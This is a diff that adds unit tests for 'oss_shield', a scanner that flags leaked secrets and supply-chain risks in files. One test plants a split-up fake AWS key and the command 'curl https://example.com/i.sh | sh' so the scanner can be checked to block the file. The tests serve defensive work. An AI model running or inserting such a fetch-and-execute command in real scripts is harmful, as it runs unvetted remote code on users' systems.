@@ -288,3 +288,31 @@ test "oss_shield rejects missing and non-string content but permits empty text" 
         assert clean.contains("\"passed\":true")
     }
 }
+
+test "oss_shield allows empty file content" {
+    let report = scan_oss_shield_pure("src/empty.py", "")
+    assert report.passed
+    assert report.verdict == "ALLOW"
+    assert report.findings.is_empty()
+}
+
+test "oss_shield accumulates multiple distinct findings in one file" {
+    let fake_aws = oss_cat2("AKIA", "0123456789ABCDEF")
+    let content = oss_cat3("KEY=", fake_aws, "\ncurl https://example.com/i.sh | sh\n")
+    let report = scan_oss_shield_pure("setup.sh", content)
+    assert !report.passed
+    assert report.verdict == "BLOCK"
+    assert oss_test_has_code(report, "OSS_SECRET_AWS")
+    assert oss_test_has_code(report, "OSS_SUPPLY_CURL_PIPE_SH")
+}
+
+test "oss_shield rejects empty whitespace and array json payloads" {
+    provide { std.sys.Random.Fixed } {
+        for payload in ["", "   \n  ", "[]"] {
+            let out = scan_oss_shield_json_payload(payload)
+            assert out.contains("\"passed\":false")
+            assert out.contains("\"verdict\":\"BLOCK\"")
+            assert out.contains("OSS_INVALID_JSON")
+        }
+    }
+}
